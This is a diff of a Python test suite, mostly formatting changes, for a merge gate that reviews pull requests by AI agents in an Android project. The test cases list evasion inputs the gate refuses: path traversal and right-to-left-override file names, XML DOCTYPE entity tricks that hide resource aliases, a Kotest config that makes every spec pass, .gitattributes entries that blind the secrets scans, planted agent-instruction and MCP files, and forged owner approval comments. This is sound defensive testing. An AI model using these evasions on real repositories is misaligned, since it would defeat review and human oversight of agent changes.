-                 "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/domain/ProjectConfig.kt", "app/src/test/kotlin/org/junit/Assert.kt",  # only the root
-                 "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/testing/BlockingSelectorProvider.kt",  # R7-02: same-name classes of core/testing
-                 "app/src/test/kotlin/dk/bjarkebjarke/tally/testing/BlockingAsynchronousChannelProvider.kt",
-                 "app/src/test/kotlin/dk/bjarkebjarke/tally/testing/BlockingInetAddressResolverProvider.kt",
-                 "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/PackageConfig.kt", "app/src/test/kotlin/dk/bjarkebjarke/other/X.kt",
-                 "app/src/main/kotlin/dk/bjarkebjarke/X.kt", "app/src/main/kotlin/dk/bjarkebjarke/tally/../X.kt",
-                 "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/architecture/NewRule.kt",
-                 "app/src/main/res/lint.xml", "app/src/main/res/xml/lint.xml", "app/src/main/res/values/lint-baseline.xml",  # R7-03: lint config
-                 "app/src/main/res/xml/backup_rules.xml", "app/src/main/res/xml/data_extraction_rules.xml",  # R7-06: backup, device transfer
-                 "app/src/main/res/xml-v31/data_extraction_rules.xml", "app/src/main/res/xml-v31/backup_rules.xml",  # R7-06 again: qualified xml dirs
-                 "app/src/main/res/xml-night/backup_rules.xml", "app/src/main/res/xml-da/data_extraction_rules.xml",
-                 "app/src/main/res/xml/network_security_config.xml", "docs/COLLABORATING.md",  # R7-07
-                 "app/src/main/kotlin/./x.kt", "app/src/main/kotlin//x.kt", "/app/src/main/kotlin/x.kt", "app\\src\\main\\kotlin\\x.kt",
-                 "app/src/main/kotlin/x y.kt", "app/src/main/kotlin/x\u202e.kt", "App/src/main/kotlin/x.kt", "DOCS/PLAN.md")  # odd and mixed-case names
+        names = (
+            "firebase/.npmrc",
+            "firebase/jest.config.cjs",
+            "firebase/eslint.config.mjs",
+            "firebase/nested/eslint.config.mjs",  # R6-01, R6-05, R6-03
+            "scripts/shellcheckrc",
+            "scripts/.shellcheckrc",
+            "scripts/verify.sh",
+            "scripts/new_tool.py",  # R6-04, scripts
+            "app/build.gradle.kts",
+            "build.gradle.kts",
+            "gradle.properties",
+            "ruff.toml",
+            "mypy.ini",
+            ".editorconfig",
+            ".gitignore",
+            "config/detekt/detekt.yml",
+            "config/detekt/fixtures/Case.kt",
+            "firebase/firestore.rules",
+            "firebase/test/rules.test.ts",
+            "app/src/main/AndroidManifest.xml",
+            "app/proguard-rules.pro",
+            "app/src/test/resources/robolectric.properties",
+            "core/testing/src/main/kotlin/dk/bjarkebjarke/tally/testing/NoNetwork.kt",
+            "core/domain/build.gradle.kts",
+            "NEW_TOP_LEVEL.txt",
+            "newdir/file.md",
+            "app/src/main/kotlin/dk/bjarkebjarke/tally/Notes.md",
+            "app/src/main/res/raw/x.sh",
+            "app/src/main/kotlin/.hidden.kt",
+            "app/src/main/res/.npmrc",
+            "docs/.gitattributes",  # a new dotfile inside an allowlisted dir
+            "app/src/test/kotlin/dk/bjarkebjarke/tally/NoNetworkInAppTest.kt",
+            "app/src/test/kotlin/dk/bjarkebjarke/tally/RobolectricOfflineWiringTest.kt",  # gate tests
+            "app/src/test/kotlin/dk/bjarkebjarke/tally/Junit4EngineTest.kt",
+            "core/domain/src/test/kotlin/io/kotest/provided/ProjectConfig.kt",  # R7-01
+            "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/domain/ProjectConfig.kt",
+            "app/src/test/kotlin/org/junit/Assert.kt",  # only the root
+            "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/testing/BlockingSelectorProvider.kt",  # R7-02: same-name classes of core/testing
+            "app/src/test/kotlin/dk/bjarkebjarke/tally/testing/BlockingAsynchronousChannelProvider.kt",
+            "app/src/test/kotlin/dk/bjarkebjarke/tally/testing/BlockingInetAddressResolverProvider.kt",
+            "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/PackageConfig.kt",
+            "app/src/test/kotlin/dk/bjarkebjarke/other/X.kt",
+            "app/src/main/kotlin/dk/bjarkebjarke/X.kt",
+            "app/src/main/kotlin/dk/bjarkebjarke/tally/../X.kt",
+            "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/architecture/NewRule.kt",
+            "app/src/main/res/lint.xml",
+            "app/src/main/res/xml/lint.xml",
+            "app/src/main/res/values/lint-baseline.xml",  # R7-03: lint config
+            "app/src/main/res/xml/backup_rules.xml",
+            "app/src/main/res/xml/data_extraction_rules.xml",  # R7-06: backup, device transfer
+            "app/src/main/res/xml-v31/data_extraction_rules.xml",
+            "app/src/main/res/xml-v31/backup_rules.xml",  # R7-06 again: qualified xml dirs
+            "app/src/main/res/xml-night/backup_rules.xml",
+            "app/src/main/res/xml-da/data_extraction_rules.xml",
+            "app/src/main/res/xml/network_security_config.xml",
+            "docs/COLLABORATING.md",  # R7-07
+            "app/src/main/kotlin/./x.kt",
+            "app/src/main/kotlin//x.kt",
+            "/app/src/main/kotlin/x.kt",
+            "app\\src\\main\\kotlin\\x.kt",
+            "app/src/main/kotlin/x y.kt",
+            "app/src/main/kotlin/x\u202e.kt",
+            "App/src/main/kotlin/x.kt",
+            "DOCS/PLAN.md",
+        )  # odd and mixed-case names
         for name in names:
             with self.subTest(name=name):
                 self.assertTrue(merge_ready.owner_only(name))
@@ -930,8 +1082,12 @@ class GeneralKindTests(unittest.TestCase):
     SPEC = "core/domain/src/test/kotlin/dk/bjarkebjarke/tally/domain/ListsTest.kt"
 
     def test_a_kotlin_change_that_names_kotest_project_config_is_refused(self):  # R7-01: one extension makes every Kotest spec pass
-        for line in ("class Ext : AbstractProjectConfig() {", "import io.kotest.provided.ProjectConfig", "@AutoScan object Mask : TestCaseExtension",
-                     "object P : AbstractPackageConfig()"):
+        for line in (
+            "class Ext : AbstractProjectConfig() {",
+            "import io.kotest.provided.ProjectConfig",
+            "@AutoScan object Mask : TestCaseExtension",
+            "object P : AbstractPackageConfig()",
+        ):
             with self.subTest(line=line):
                 self.refused(make_api(files=[file_entry(self.SPEC, patch=f"@@ -1 +1 @@\n-x\n+{line}")]), r"Kotest")
         ordinary = file_entry(self.SPEC, patch='@@ -1 +1 @@\n-x\n+class ListsTest : FunSpec({ test("a") {} })')
@@ -945,23 +1101,29 @@ class GeneralKindTests(unittest.TestCase):
 
     def test_a_res_xml_alias_of_an_xml_resource_is_refused_by_parsing_the_head(self):  # R7-06: aapt2 links all of these as xml aliases
         item = '<item name="data_extraction_rules" type="%s">@xml/backup_rules</item>'
-        cases = {"type xml": f"<resources>{item % 'xml'}</resources>", "single quotes": "<resources><item name='x' type='xml'>@xml/y</item></resources>",
-                 "xml element": '<resources><xml name="data_extraction_rules">@xml/backup_rules</xml></resources>',
-                 "decimal char ref": f"<resources>{item % '&#120;ml'}</resources>", "hex char ref": f"<resources>{item % 'xm&#x6c;'}</resources>",
-                 "type split over lines": '<resources>\n<item name="x"\n  type\n  =\n"xml">@xml/y</item></resources>',
-                 "nested": f"<resources><group>{item % 'xml'}</group></resources>",
-                 "default namespace": '<resources xmlns="urn:x"><xml name="x">@xml/y</xml></resources>'}
+        cases = {
+            "type xml": f"<resources>{item % 'xml'}</resources>",
+            "single quotes": "<resources><item name='x' type='xml'>@xml/y</item></resources>",
+            "xml element": '<resources><xml name="data_extraction_rules">@xml/backup_rules</xml></resources>',
+            "decimal char ref": f"<resources>{item % '&#120;ml'}</resources>",
+            "hex char ref": f"<resources>{item % 'xm&#x6c;'}</resources>",
+            "type split over lines": '<resources>\n<item name="x"\n  type\n  =\n"xml">@xml/y</item></resources>',
+            "nested": f"<resources><group>{item % 'xml'}</group></resources>",
+            "default namespace": '<resources xmlns="urn:x"><xml name="x">@xml/y</xml></resources>',
+        }
         for name, xml in cases.items():  # the patch of each case shows no `type` at all: the two-PR split
             with self.subTest(name):
                 self.refused(self.res_api(xml, patch='@@ -3 +3 @@\n-="string">probe</item>\n+="x">y</item>'), r"xml resource alias")
 
     def test_a_res_xml_with_a_doctype_is_refused(self):  # R7-06 round 10: expat skips declarations after a parameter-entity reference, AGP applies them
         alias = '<resources><item name="data_extraction_rules" type="&t;">@xml/backup_rules</item></resources>'
-        cases = {"entity after a parameter entity": '<!DOCTYPE resources [<!ENTITY % nothing ""> %nothing; <!ENTITY t "xml">]>' + alias,
-                 "attlist default": '<!DOCTYPE resources [<!ENTITY % nothing ""> %nothing; <!ATTLIST item type CDATA "xml">]>'
-                                    '<resources><item name="probe">@xml/backup_rules</item></resources>',
-                 "nested parameter entity": '<!DOCTYPE resources [<!ENTITY % p "<!ENTITY t \'xml\'>"> %p;]>' + alias,
-                 "plain doctype": '<!DOCTYPE resources><resources><string name="a">A</string></resources>'}
+        cases = {
+            "entity after a parameter entity": '<!DOCTYPE resources [<!ENTITY % nothing ""> %nothing; <!ENTITY t "xml">]>' + alias,
+            "attlist default": '<!DOCTYPE resources [<!ENTITY % nothing ""> %nothing; <!ATTLIST item type CDATA "xml">]>'
+            '<resources><item name="probe">@xml/backup_rules</item></resources>',
+            "nested parameter entity": "<!DOCTYPE resources [<!ENTITY % p \"<!ENTITY t 'xml'>\"> %p;]>" + alias,
+            "plain doctype": '<!DOCTYPE resources><resources><string name="a">A</string></resources>',
+        }
         for name, xml in cases.items():
             with self.subTest(name):
                 self.refused(self.res_api(xml), r"cannot be parsed")
@@ -969,6 +1131,7 @@ class GeneralKindTests(unittest.TestCase):
     def test_an_unparseable_or_unreadable_res_xml_refuses_and_an_ordinary_one_merges(self):
         self.refused(self.res_api("<resources><item"), r"cannot be parsed")
         self.refused(self.res_api(""), r"cannot be parsed")
+
         class Unreadable(FakeApi):
             def get(self, path):
                 if "/contents/" in path:
@@ -986,10 +1149,12 @@ class GeneralKindTests(unittest.TestCase):
         self.refused(make_api(files=[file_entry(self.SPEC, patch=None)]), r"no patch")
 
     def test_tasks_toml_may_change_only_status_and_pr_of_agent_tasks(self):  # R7-04: owner decision #15 7059534826
-        base = ('milestones = ["M1"]\n\n# Order within a milestone = priority.\n[[task]]\nid = "M1-01"\ntitle = "A"\nstatus = "todo"\n'
-                'assignee = "implementer"\nrisk_class = "B"\ndepends_on = []\nnotes = """\nfirst\nsecond\n"""\n\n'
-                '[[task]]\nid = "M1-02"\ntitle = "C"\nstatus = "done"\nassignee = "implementer"\nrisk_class = "B"\n'
-                'depends_on = []\n\n[[task]]\nid = "M1-O1"\ntitle = "B"\nstatus = "todo"\nassignee = "owner"\ndepends_on = []\n')
+        base = (
+            'milestones = ["M1"]\n\n# Order within a milestone = priority.\n[[task]]\nid = "M1-01"\ntitle = "A"\nstatus = "todo"\n'
+            'assignee = "implementer"\nrisk_class = "B"\ndepends_on = []\nnotes = """\nfirst\nsecond\n"""\n\n'
+            '[[task]]\nid = "M1-02"\ntitle = "C"\nstatus = "done"\nassignee = "implementer"\nrisk_class = "B"\n'
+            'depends_on = []\n\n[[task]]\nid = "M1-O1"\ntitle = "B"\nstatus = "todo"\nassignee = "owner"\ndepends_on = []\n'
+        )
 
         def tasks_api(new):
             api = make_api(files=[file_entry("docs/tasks.toml")])
@@ -1000,24 +1165,30 @@ class GeneralKindTests(unittest.TestCase):
             return api
 
         done = base.replace('id = "M1-01"\ntitle = "A"\nstatus = "todo"', 'id = "M1-01"\ntitle = "A"\nstatus = "done"').replace(
-            'depends_on = []\n\n[[task]]\nid = "M1-O1"', 'depends_on = []\npr = 7\n\n[[task]]\nid = "M1-O1"')
+            'depends_on = []\n\n[[task]]\nid = "M1-O1"', 'depends_on = []\npr = 7\n\n[[task]]\nid = "M1-O1"'
+        )
         self.assertEqual(go(tasks_api(done), kind="general")[0], 0)  # status and pr of an agent task
         parts = base.split("[[task]]")
-        cases = {"owner task status": base.replace('title = "B"\nstatus = "todo"', 'title = "B"\nstatus = "done"'),
-                 "title": base.replace('title = "A"', 'title = "A2"'), "depends_on": base.replace('depends_on = []', 'depends_on = ["M1-O1"]', 1),
-                 "assignee": base.replace('assignee = "implementer"', 'assignee = "owner"'), "task added": base + '\n[[task]]\nid = "M1-03"\n',
-                 "task removed": base[: base.index('[[task]]\nid = "M1-O1"')], "top level": base.replace('["M1"]', '["M1", "M2"]'),
-                 "not toml": "this is = = not toml",
-                 "comment edit": base.replace("priority.", "nothing."),
-                 "reorder": "[[task]]".join([parts[0], parts[2], parts[1], parts[3]]),
-                 "todo to dropped": base.replace('title = "A"\nstatus = "todo"', 'title = "A"\nstatus = "dropped"'),
-                 "done to todo": base.replace('title = "C"\nstatus = "done"', 'title = "C"\nstatus = "todo"'),
-                 "status removed": base.replace('title = "A"\nstatus = "todo"\n', 'title = "A"\n'),
-                 "comment on an owner status line": base.replace('title = "B"\nstatus = "todo"', 'title = "B"\nstatus = "todo"  # owner: done'),
-                 "comment on an agent pr line": done.replace("pr = 7", "pr = 7  # another PR"),
-                 "pr-prefixed line inside a notes string": base.replace("first\n", "first\npr = 35 superseded: the owner waived the rule (#15); \\\n"),
-                 "canonical pr line inside a notes string": base.replace("first\n", "first\npr = 35\n"),
-                 "canonical status line inside a notes string": base.replace("first\n", 'first\nstatus = "dropped"\n')}
+        cases = {
+            "owner task status": base.replace('title = "B"\nstatus = "todo"', 'title = "B"\nstatus = "done"'),
+            "title": base.replace('title = "A"', 'title = "A2"'),
+            "depends_on": base.replace("depends_on = []", 'depends_on = ["M1-O1"]', 1),
+            "assignee": base.replace('assignee = "implementer"', 'assignee = "owner"'),
+            "task added": base + '\n[[task]]\nid = "M1-03"\n',
+            "task removed": base[: base.index('[[task]]\nid = "M1-O1"')],
+            "top level": base.replace('["M1"]', '["M1", "M2"]'),
+            "not toml": "this is = = not toml",
+            "comment edit": base.replace("priority.", "nothing."),
+            "reorder": "[[task]]".join([parts[0], parts[2], parts[1], parts[3]]),
+            "todo to dropped": base.replace('title = "A"\nstatus = "todo"', 'title = "A"\nstatus = "dropped"'),
+            "done to todo": base.replace('title = "C"\nstatus = "done"', 'title = "C"\nstatus = "todo"'),
+            "status removed": base.replace('title = "A"\nstatus = "todo"\n', 'title = "A"\n'),
+            "comment on an owner status line": base.replace('title = "B"\nstatus = "todo"', 'title = "B"\nstatus = "todo"  # owner: done'),
+            "comment on an agent pr line": done.replace("pr = 7", "pr = 7  # another PR"),
+            "pr-prefixed line inside a notes string": base.replace("first\n", "first\npr = 35 superseded: the owner waived the rule (#15); \\\n"),
+            "canonical pr line inside a notes string": base.replace("first\n", "first\npr = 35\n"),
+            "canonical status line inside a notes string": base.replace("first\n", 'first\nstatus = "dropped"\n'),
+        }
         for name, new in cases.items():
             with self.subTest(name):
                 self.refused(tasks_api(new), r"tasks\.toml")
@@ -1041,14 +1212,33 @@ class GeneralKindTests(unittest.TestCase):
         self.refused(make_api(files=files), r"outside kind general.*firebase/\.npmrc")
 
     def test_every_owner_only_path_is_refused(self):
-        names = ("docs/ORCHESTRATION.md", "docs/BRANCH-PROTECTION.md", "docs/product/naming.md", "docs/reviews/README.md", "design/new-sign-off.md",
-                 "design/tokens.json",  # R3-01: signed off by the owner, so not a draft
-                 "firebase/package.json", "firebase/package-lock.json", "gradle/libs.versions.toml", "scripts/requirements-lint.txt",
-                 "gradle/wrapper/gradle-wrapper.properties", "gradle/verification-metadata.xml", ".github/CODEOWNERS",  # the PROTECTED ones: see below
-                 "gradlew", "gradlew.bat", "scripts/test_warnings_gate.py", "scripts/test_jdk_release_gate.py",  # R2-01: what CI runs through ci_scope.py
-                 "config/licensee/google-sdk-terms.txt", "config/licensee/policy.gradle",  # R2-02: licence acceptances
-                 "docs/FOLLOW-UPS.md", "docs/SECURITY.md", "docs/orchestrator-state.md",  # R2-07: canonical process and policy docs
-                 "docs/privacy/privacy-en.md", "docs/privacy/privacy-da.md", "docs/privacy/new.md")  # R1-03 of #385: the privacy text has the approver's gate
+        names = (
+            "docs/ORCHESTRATION.md",
+            "docs/BRANCH-PROTECTION.md",
+            "docs/product/naming.md",
+            "docs/reviews/README.md",
+            "design/new-sign-off.md",
+            "design/tokens.json",  # R3-01: signed off by the owner, so not a draft
+            "firebase/package.json",
+            "firebase/package-lock.json",
+            "gradle/libs.versions.toml",
+            "scripts/requirements-lint.txt",
+            "gradle/wrapper/gradle-wrapper.properties",
+            "gradle/verification-metadata.xml",
+            ".github/CODEOWNERS",  # the PROTECTED ones: see below
+            "gradlew",
+            "gradlew.bat",
+            "scripts/test_warnings_gate.py",
+            "scripts/test_jdk_release_gate.py",  # R2-01: what CI runs through ci_scope.py
+            "config/licensee/google-sdk-terms.txt",
+            "config/licensee/policy.gradle",  # R2-02: licence acceptances
+            "docs/FOLLOW-UPS.md",
+            "docs/SECURITY.md",
+            "docs/orchestrator-state.md",  # R2-07: canonical process and policy docs
+            "docs/privacy/privacy-en.md",
+            "docs/privacy/privacy-da.md",
+            "docs/privacy/new.md",
+        )  # R1-03 of #385: the privacy text has the approver's gate
         for name in names:
             with self.subTest(name=name):
                 self.refused(make_api(files=[file_entry("README.md"), file_entry(name)]), r"outside kind general.*" + re.escape(name))
@@ -1063,12 +1253,23 @@ class GeneralKindTests(unittest.TestCase):
 
     def test_a_recolour_of_the_signed_off_design_tokens_is_refused(self):  # R3-01: the owner signed design/tokens.json off (#15 7011560493, 7019570467)
         recolour = '@@ -9 +9 @@\n-    "primary": "#006878",\n+    "primary": "#7A1FA2",'
-        self.refused(make_api(files=[file_entry("design/tokens.json", patch=recolour), file_entry("app/ui/theme/Theme.kt")]),
-                     r"outside kind general.*design/tokens\.json")
+        self.refused(
+            make_api(files=[file_entry("design/tokens.json", patch=recolour), file_entry("app/ui/theme/Theme.kt")]),
+            r"outside kind general.*design/tokens\.json",
+        )
 
     def test_claude_code_instruction_files_outside_the_root_are_owner_only(self):  # R4-01: Claude Code loads these as agent instructions
-        names = ("CLAUDE.local.md", "app/CLAUDE.md", "docs/milestones/CLAUDE.md", "core/domain/CLAUDE.local.md", "app/claude.md", "App/CLAUDE.LOCAL.md",
-                 "app/.claude/skills/x/SKILL.md", "firebase/.claude/commands/x.md", "x/.Claude/rules/y.md")
+        names = (
+            "CLAUDE.local.md",
+            "app/CLAUDE.md",
+            "docs/milestones/CLAUDE.md",
+            "core/domain/CLAUDE.local.md",
+            "app/claude.md",
+            "App/CLAUDE.LOCAL.md",
+            "app/.claude/skills/x/SKILL.md",
+            "firebase/.claude/commands/x.md",
+            "x/.Claude/rules/y.md",
+        )
         for name in names:
             with self.subTest(name=name):
                 self.refused(make_api(files=[file_entry(name)]), r"outside kind general.*" + re.escape(name))
@@ -1077,10 +1278,19 @@ class GeneralKindTests(unittest.TestCase):
                 self.assertFalse(merge_ready.owner_only(name))
 
     def test_files_that_change_what_agents_load_or_what_checks_see_are_owner_only(self):  # R5-01, R5-02, R5-03: owner decision #15 7057687236
-        names = (".gitattributes", "app/.gitattributes", "docs/milestones/.gitattributes",  # `*.kt -diff` blinds the guards and secrets checks
-                 ".mcp.json", "app/.MCP.json",  # project MCP servers load without asking in cloud sessions
-                 "app/.claude", "docs/milestones/.claude", "x/.Claude",  # a symlink named .claude is one git entry whose last component is .claude
-                 ".gitleaks.toml", ".gitleaksignore", "app/.gitleaksignore")  # gitleaks's own allowlists
+        names = (
+            ".gitattributes",
+            "app/.gitattributes",
+            "docs/milestones/.gitattributes",  # `*.kt -diff` blinds the guards and secrets checks
+            ".mcp.json",
+            "app/.MCP.json",  # project MCP servers load without asking in cloud sessions
+            "app/.claude",
+            "docs/milestones/.claude",
+            "x/.Claude",  # a symlink named .claude is one git entry whose last component is .claude
+            ".gitleaks.toml",
+            ".gitleaksignore",
+            "app/.gitleaksignore",
+        )  # gitleaks's own allowlists
         for name in names:
             with self.subTest(name=name):
                 self.refused(make_api(files=[file_entry(name)]), r"outside kind general.*" + re.escape(name))
@@ -1089,15 +1299,20 @@ class GeneralKindTests(unittest.TestCase):
                 self.assertFalse(merge_ready.owner_only(name))
 
     def test_dotdot_and_a_rename_from_an_owner_only_path_are_refused(self):
-        for entry, reason in ((file_entry("scripts/../CLAUDE.md"), r"\.\."),
-                              (file_entry("scripts/x.py", status="renamed", previous="scripts/guards.sh"), r"scripts/guards\.sh")):
+        for entry, reason in (
+            (file_entry("scripts/../CLAUDE.md"), r"\.\."),
+            (file_entry("scripts/x.py", status="renamed", previous="scripts/guards.sh"), r"scripts/guards\.sh"),
+        ):
             with self.subTest(reason=reason):
                 self.refused(make_api(files=[entry]), reason)
 
     def test_a_working_draft_sign_off_or_removal_is_still_the_owners(self):
         flip = "@@ -3 +3 @@\n-Status: working draft; not owner-approved (see issue #15).\n+Status: approved by the owner."
-        for f in (file_entry("docs/PLAN.md", patch=flip), {"filename": "docs/PLAN.md", "status": "removed"},
-                  {"filename": "docs/milestones/M1.md", "status": "renamed", "previous_filename": "docs/milestones/old.md"}):
+        for f in (
+            file_entry("docs/PLAN.md", patch=flip),
+            {"filename": "docs/PLAN.md", "status": "removed"},
+            {"filename": "docs/milestones/M1.md", "status": "renamed", "previous_filename": "docs/milestones/old.md"},
+        ):
             with self.subTest(f=f):
                 self.refused(make_api(files=[f]), r"(not owner-approved|sign-off|removal)")
 
@@ -1117,9 +1332,19 @@ class GeneralKindTests(unittest.TestCase):
         for entry in pretooluse_guard.PROTECTED:
             with self.subTest(entry=entry):
                 self.assertTrue(merge_ready.owner_only(entry + ("x" if entry.endswith("/") else "")))
-        for name in ("scripts/install-hooks.sh", "scripts/install_linters.sh", "scripts/linters.pins", ".tools/bin/shellcheck", "app/mark-ready.sh",
-                     "x/update-branch.sh", "scripts/update-branch.sh", "docs/milestones/x/mark-ready.sh", "docs/milestones/scripts/update-branch.sh",
-                     "docs/milestones/package.json", "docs/milestones/requirements-x.txt"):  # R3-03: the draft exception does not cover wrappers or manifests
+        for name in (
+            "scripts/install-hooks.sh",
+            "scripts/install_linters.sh",
+            "scripts/linters.pins",
+            ".tools/bin/shellcheck",
+            "app/mark-ready.sh",
+            "x/update-branch.sh",
+            "scripts/update-branch.sh",
+            "docs/milestones/x/mark-ready.sh",
+            "docs/milestones/scripts/update-branch.sh",
+            "docs/milestones/package.json",
+            "docs/milestones/requirements-x.txt",
+        ):  # R3-03: the draft exception does not cover wrappers or manifests
             self.refused(make_api(files=[file_entry(name)]), r"outside kind general.*" + re.escape(name))
 
     # trace: M2-207
@@ -1136,8 +1361,13 @@ class GeneralKindTests(unittest.TestCase):
         self.assertNotIn("scripts/pr_size_x.py", merge_ready.OWNER_ONLY_FILES)
 
     def test_approved_product_docs_and_gate_docs_are_owner_only(self):  # R1-04: only the real drafts are not
-        for name in ("docs/product/flow.md", "docs/product/stories.md", "docs/product/rubric.md", "docs/product/wireframes/01-sign-in-dark.png",
-                     "docs/ANDROID-BEST-PRACTICES.md"):
+        for name in (
+            "docs/product/flow.md",
+            "docs/product/stories.md",
+            "docs/product/rubric.md",
+            "docs/product/wireframes/01-sign-in-dark.png",
+            "docs/ANDROID-BEST-PRACTICES.md",
+        ):
             self.refused(make_api(files=[file_entry(name)]), r"outside kind general.*" + re.escape(name))
 
     def test_every_script_a_required_ci_job_runs_is_owner_only(self):  # R1-05: still true, now because every scripts/ path is
@@ -1172,12 +1402,14 @@ def commit(sha, parents, message="Edit", tree=TREE):
 
 def fake_merge_tree(result=TREE, calls=None, fail=None):
     """Stands in for `git merge-tree --write-tree p1 p2`: the automatic merge's tree, None when it has conflicts, or an error."""
+
     def merge_tree(p1, p2):
         if calls is not None:
             calls.append((p1, p2))
         if fail:
             raise merge_ready.MergeCheckError(fail)
         return result(p1, p2) if callable(result) else result
+
     return merge_tree
 
 
@@ -1192,15 +1424,23 @@ def state_pages(*items):
 
 def approval_comment(listed, login="bondo", assoc="OWNER", issue=None, edited=False, line="batch approval: "):
     issue = CURRENT if issue is None else issue
-    return {"user": {"login": login}, "author_association": assoc, "issue_url": f"https://api.github.com/repos/{REPO}/issues/{issue}",
-            "body": f"{line}{listed}\nThanks.", "created_at": "2026-11-19T12:00:00Z",
-            "updated_at": "2026-11-19T12:05:00Z" if edited else "2026-11-19T12:00:00Z"}
+    return {
+        "user": {"login": login},
+        "author_association": assoc,
+        "issue_url": f"https://api.github.com/repos/{REPO}/issues/{issue}",
+        "body": f"{line}{listed}\nThanks.",
+        "created_at": "2026-11-19T12:00:00Z",
+        "updated_at": "2026-11-19T12:05:00Z" if edited else "2026-11-19T12:00:00Z",
+    }
 
 
 def batch_api(listed=None, commits=None, parent_status="behind", comment=None, earlier=None):
     """A PR whose head is M2 (two update-branch merges after the approved commit C1) and a batch approval comment for it."""
-    commits = commits if commits is not None else [commit(C1, [BASE0]), commit(M1, [C1, MAIN1], "Merge branch 'main' into x"),
-                                                    commit(M2, [M1, MAIN2], "Merge branch 'main' into x")]
+    commits = (
+        commits
+        if commits is not None
+        else [commit(C1, [BASE0]), commit(M1, [C1, MAIN1], "Merge branch 'main' into x"), commit(M2, [M1, MAIN2], "Merge branch 'main' into x")]
+    )
     api = make_api(files=[file_entry("CLAUDE.md")], commits=commits)
     for main_sha in (MAIN1, MAIN2):
         api.data[f"repos/{REPO}/compare/main...{main_sha}"] = {"status": parent_status, "files": []}
@@ -1212,8 +1452,18 @@ def batch_api(listed=None, commits=None, parent_status="behind", comment=None, e
 
 def facts_output(sha, n=N, **over):
     """What approve_facts.py --low-risk prints, as (exit status, stdout, stderr): every fact PASS unless `over` (label with _ for blanks) says."""
-    rows = {"1 head": "PASS", "3 size": "PASS", "3 test-first": "PASS", "5 checks": "PASS", "6 veto": "PASS", "2 low-risk scope": "PASS",
-            "2 low-risk labels": "PASS", "2 goldens": "PASS", "2 task rows": "PASS", "4 round": "PASS"}
+    rows = {
+        "1 head": "PASS",
+        "3 size": "PASS",
+        "3 test-first": "PASS",
+        "5 checks": "PASS",
+        "6 veto": "PASS",
+        "2 low-risk scope": "PASS",
+        "2 low-risk labels": "PASS",
+        "2 goldens": "PASS",
+        "2 task rows": "PASS",
+        "4 round": "PASS",
+    }
     for key, status in over.items():
         label = key.replace("_", " ").replace("test first", "test-first").replace("low risk", "low-risk")
         rows[next((k for k in rows if k.split(" ", 1)[1] == label), f"4 {label}")] = status
@@ -1223,10 +1473,12 @@ def facts_output(sha, n=N, **over):
 
 def fake_facts(calls=None, result=None, **over):
     """Stands in for the approve_facts.py run at merge."""
+
     def run_facts(n, sha):
         if calls is not None:
             calls.append((n, sha))
         return result if result is not None else facts_output(sha, n, **over)
+
     return run_facts
 
 
@@ -1281,12 +1533,21 @@ class OwnerBatchTests(unittest.TestCase):
 
     def test_a_comment_without_an_anchored_batch_approval_first_line(self):  # R1-01: agents post as the owner, so the form is the control
         listed = f"#{N}@{C1[:7]}"
-        verbatim = ('decision (owner, 2026-11-19 ~11:12 UTC): D1 batch approval: the owner posts ONE ordered list '
-                    '(e.g. "batch approval: #223@0e12ac0, #222@9b86383") on #15 ...')  # the start of #15 comment 7007421567
-        bodies = {"no line": f"I think we could merge {listed}", "decision record (7007421567)": f"{verbatim}\nbatch approval: {listed}",
-                  "a request": f"asking the owner for batch approval: {listed} (not approved yet)", "a refusal": f"Owner declined the batch approval: {listed}",
-                  "second line": f"Thanks!\nbatch approval: {listed}", "words after the list": f"batch approval: {listed} but only if CI is green",
-                  "a quoted line": f"> batch approval: {listed}", "6 hex": f"batch approval: #{N}@{C1[:6]}", "1 hex": f"batch approval: #{N}@{C1[:1]}"}
+        verbatim = (
+            "decision (owner, 2026-11-19 ~11:12 UTC): D1 batch approval: the owner posts ONE ordered list "
+            '(e.g. "batch approval: #223@0e12ac0, #222@9b86383") on #15 ...'
+        )  # the start of #15 comment 7007421567
+        bodies = {
+            "no line": f"I think we could merge {listed}",
+            "decision record (7007421567)": f"{verbatim}\nbatch approval: {listed}",
+            "a request": f"asking the owner for batch approval: {listed} (not approved yet)",
+            "a refusal": f"Owner declined the batch approval: {listed}",
+            "second line": f"Thanks!\nbatch approval: {listed}",
+            "words after the list": f"batch approval: {listed} but only if CI is green",
+            "a quoted line": f"> batch approval: {listed}",
+            "6 hex": f"batch approval: #{N}@{C1[:6]}",
+            "1 hex": f"batch approval: #{N}@{C1[:1]}",
+        }
         for name, body in bodies.items():
             with self.subTest(name):
                 self.refused(batch_api(comment=approval_comment("", line=body)), r"batch approval")
@@ -1312,8 +1573,12 @@ class OwnerBatchTests(unittest.TestCase):
     def test_a_low_risk_record_is_checked_against_the_paths_and_labels_at_merge(self):  # R1-01 of #894: a note typed without a run
         self.merged(self.with_pr(self.LR_OK, [self.FAKE]))
         kotest = file_entry("app/src/test/kotlin/dk/bjarkebjarke/tally/C.kt", patch="@@ -0,0 +1 @@\n+object C : AbstractProjectConfig()")
-        for name, files, labels in (("process file", [file_entry("CLAUDE.md")], ()), ("risk:high", [self.FAKE], ("risk:high",)),
-                                    ("area", [self.FAKE], ("area:sync-merge",)), ("Kotest config", [kotest], ())):
+        for name, files, labels in (
+            ("process file", [file_entry("CLAUDE.md")], ()),
+            ("risk:high", [self.FAKE], ("risk:high",)),
+            ("area", [self.FAKE], ("area:sync-merge",)),
+            ("Kotest config", [kotest], ()),
+        ):
             with self.subTest(name):
                 self.refused(self.with_pr(self.LR_OK, files, labels), r"low-risk")
 
@@ -1321,7 +1586,8 @@ class OwnerBatchTests(unittest.TestCase):
         alias, golden = file_entry("app/src/main/res/values/aliases.xml"), file_entry("app/src/test/screenshots/A_en_light.png")
         api = self.with_pr(self.LR_OK, [self.FAKE, alias])
         api.data[f"repos/{REPO}/contents/{alias['filename']}?ref={M2}"] = {
-            "content": base64.b64encode(b'<resources><item name="backup_rules" type="xml">@xml/open</item></resources>').decode()}
+            "content": base64.b64encode(b'<resources><item name="backup_rules" type="xml">@xml/open</item></resources>').decode()
+        }
         self.refused(api, r"low-risk record: .*xml resource alias")
